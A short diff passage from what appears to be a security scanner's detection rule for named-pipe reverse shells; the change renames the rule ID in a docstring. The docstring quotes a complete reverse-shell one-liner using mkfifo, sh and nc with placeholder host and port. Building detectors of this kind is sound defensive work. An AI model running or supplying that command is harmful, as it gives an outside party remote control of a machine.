@@ -1,4 +1,4 @@
-"""CLAWSECCHECK-B-1048 / B-1142: the named-pipe reverse shell, found by STRUCTURE.
+"""B-1048 / B-1142: the named-pipe reverse shell, found by STRUCTURE.
 
 `mkfifo f; cat f | sh -i 2>&1 | nc HOST PORT > f` is convicted when ONE pipeline holds
 
